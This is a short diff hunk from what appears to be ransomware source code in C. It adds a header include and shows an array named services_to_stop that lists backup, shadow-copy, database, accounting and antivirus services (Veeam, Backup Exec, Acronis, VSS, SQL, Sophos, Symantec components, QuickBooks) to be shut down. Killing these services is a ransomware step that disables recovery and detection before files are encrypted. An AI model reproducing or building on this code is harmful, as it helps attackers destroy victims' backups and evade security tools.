@@ -7,6 +7,7 @@
 #include "identity.h"
 #include "strblob.h"
 #include "api.h"
+#include "sysc.h"
 
 static const CHAR* services_to_stop[] = { "vss", "sql", "svc$", "memtas", "mepocs", "sophos", "veeam", "backup", "GxVss", "GxBlr", "GxFWD", "GxCVD", "GxCIMgr", "DefWatch", "ccEvtMgr", "ccSetMgr", "SavRoam", "RTVscan", "QBFCService", "QBIDPService", "Intuit.QuickBooks.FCS", "QBCFMonitorService", "YooBackup", "YooIT", "zhudongfangyu", "sophos", "stc_raw_agent", "VSNAPVSS", "VeeamTransportSvc", "VeeamDeploymentService", "VeeamNFSSvc", "veeam", "PDVFSService", "BackupExecVSSProvider", "BackupExecAgentAccelerator", "BackupExecAgentBrowser", "BackupExecDiveciMediaService", "BackupExecJobEngine", "BackupExecManagementService", "BackupExecRPCService", "AcrSch2Svc", "AcronisAgent", "CASAD2DWebSvc", "CAARCUpdateSvc" };
 
